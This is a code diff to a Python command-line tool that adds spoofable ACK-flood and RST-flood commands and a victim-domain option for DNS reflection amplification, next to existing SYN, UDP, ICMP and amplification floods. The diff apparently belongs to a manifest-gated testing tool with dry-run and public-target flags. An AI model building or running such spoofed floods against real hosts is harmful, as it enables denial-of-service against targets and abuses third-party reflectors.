@@ -208,6 +208,83 @@ def syn_flood_cmd(
     )
 
 
+def _run_tcp_control(
+    cls_name: str,
+    target: str,
+    port: int,
+    rate: int,
+    spoof: bool,
+    source_ip: str | None,
+    batch: int,
+    threads: int,
+    allow_public: bool,
+    dry_run: bool,
+) -> None:
+    from attack import ack_flood, rst_flood
+
+    cls = ack_flood.ACKFloodAttack if cls_name == "ack" else rst_flood.RSTFloodAttack
+    _run_attack(
+        cls,
+        target,
+        port=port,
+        rate=rate,
+        spoof=spoof,
+        source_ip=source_ip,
+        batch=batch,
+        threads=threads,
+        allow_public=allow_public,
+        dry_run=dry_run,
+    )
+
+
+@attack.command("ack-flood")
+@click.option("--target", "-t", required=True)
+@click.option("--port", "-p", default=80, type=int)
+@click.option("--rate", "-r", default=1000, type=int)
+@click.option("--spoof/--no-spoof", default=False)
+@click.option("--source-ip", help="Source address used with --spoof")
+@click.option("--batch", default=0, type=int, help="Packets per sendmmsg batch (0=auto)")
+@click.option("--threads", "-n", default=10, type=int, help="Worker processes")
+@click.option("--allow-public", is_flag=True, help="Allow a direct target outside a manifest")
+@click.option("--dry-run", is_flag=True, help="Validate and print the plan without sending")
+def ack_flood_cmd(
+    target: str,
+    port: int,
+    rate: int,
+    spoof: bool,
+    source_ip: str | None,
+    batch: int,
+    threads: int,
+    allow_public: bool,
+    dry_run: bool,
+) -> None:
+    _run_tcp_control("ack", target, port, rate, spoof, source_ip, batch, threads, allow_public, dry_run)
+
+
+@attack.command("rst-flood")
+@click.option("--target", "-t", required=True)
+@click.option("--port", "-p", default=80, type=int)
+@click.option("--rate", "-r", default=1000, type=int)
+@click.option("--spoof/--no-spoof", default=False)
+@click.option("--source-ip", help="Source address used with --spoof")
+@click.option("--batch", default=0, type=int, help="Packets per sendmmsg batch (0=auto)")
+@click.option("--threads", "-n", default=10, type=int, help="Worker processes")
+@click.option("--allow-public", is_flag=True, help="Allow a direct target outside a manifest")
+@click.option("--dry-run", is_flag=True, help="Validate and print the plan without sending")
+def rst_flood_cmd(
+    target: str,
+    port: int,
+    rate: int,
+    spoof: bool,
+    source_ip: str | None,
+    batch: int,
+    threads: int,
+    allow_public: bool,
+    dry_run: bool,
+) -> None:
+    _run_tcp_control("rst", target, port, rate, spoof, source_ip, batch, threads, allow_public, dry_run)
+
+
 @attack.command("udp-flood")
 @click.option("--target", "-t", required=True)
 @click.option("--port", "-p", default=53, type=int)
@@ -309,8 +386,11 @@ def icmp_flood_cmd(
 @click.option("--service", "-s", default="dns", type=click.Choice(["dns", "ntp", "memcached", "ssdp"]))
 @click.option("--rate", default=100, type=int)
 @click.option("--allow-public", is_flag=True, help="Allow a public reflector/victim outside a manifest")
+@click.option("--qname", default="", help="Victim domain suffix for DNS queries (random label prepended)")
 @click.option("--dry-run", is_flag=True, help="Validate and print the plan without sending")
-def amp_cmd(target: str, reflector: str, service: str, rate: int, allow_public: bool, dry_run: bool) -> None:
+def amp_cmd(
+    target: str, reflector: str, service: str, rate: int, allow_public: bool, qname: str, dry_run: bool
+) -> None:
     from attack.amplification import AmplificationAttack
 
     svc_ports = {"dns": 53, "ntp": 123, "memcached": 11211, "ssdp": 1900}
@@ -324,6 +404,7 @@ def amp_cmd(target: str, reflector: str, service: str, rate: int, allow_public: 
         spoof_src=target,
         allow_public=allow_public,
         dry_run=dry_run,
+        qname=qname,
     )
 
 
@@ -955,7 +1036,7 @@ def _run_attack(cls, target: str, *, allow_public: bool = False, dry_run: bool =
         if workers:
             click.echo(f"workers={workers}")
         click.echo(f"limits: {registry_.get(target_id).limits}")
-        if cls.name in {"syn_flood", "udp_flood", "icmp_flood", "amplification"}:
+        if cls.name in {"syn_flood", "ack_flood", "rst_flood", "udp_flood", "icmp_flood", "amplification"}:
             from utils.packet import PacketCrafter
 
             ok, reason = PacketCrafter.ensure_privileges()
